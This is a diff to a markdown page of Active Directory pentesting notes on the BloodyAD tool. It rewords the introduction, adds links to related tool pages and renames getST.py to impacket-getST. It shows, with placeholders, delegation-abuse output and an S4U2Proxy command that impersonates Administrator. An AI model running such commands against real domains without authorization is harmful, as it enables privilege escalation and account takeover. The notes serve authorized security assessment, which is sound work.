@@ -1,7 +1,6 @@
 # BloodyAD
 
-
-[BloodyAD](https://github.com/CravateRouge/bloodyAD) performs targeted LDAP and SAMR operations against a domain controller. It is useful for reading directory attributes and for abusing delegated permissions during an authorized Active Directory assessment.
+[BloodyAD](https://github.com/CravateRouge/bloodyAD) is the canonical tool for **LDAP/SAMR object operations and permissions** (reading directory attributes and abusing delegated ACLs). For protocol enumeration and credential validation, see [NetExec (`nxc`)](netexec.md); for attack-path graphing, see [BloodHound & SharpHound](bloodhound.md).
 
 > References: [BloodyAD notes - GenericWrite example](https://notes.incendium.rocks/pentesting-notes/windows-pentesting/tools/bloodyad#genericwrite-example) | [BloodyAD cheatsheet](https://sn0xs-organization.gitbook.io/notes/cheatsheets/bloodyad)
 
@@ -390,10 +389,10 @@ bloodyAD -d '<DOMAIN>' --host <DC_IP> \
 [+] <CONTROLLED_USER> can now impersonate users on <TARGET_COMPUTER>$ via S4U2Proxy
 ```
 
-The delegation is only the setup step. Impersonation still requires an S4U2Proxy request, typically with Impacket's `getST.py`:
+The delegation is only the setup step. Impersonation still requires an S4U2Proxy request, typically with Impacket's `impacket-getST`:
 
 ```bash
-getST.py -spn cifs/<TARGET_HOST> -impersonate Administrator \
+impacket-getST -spn cifs/<TARGET_HOST> -impersonate Administrator \
   -dc-ip <DC_IP> '<DOMAIN>/<CONTROLLED_USER>:<PASSWORD>'
 ```
 
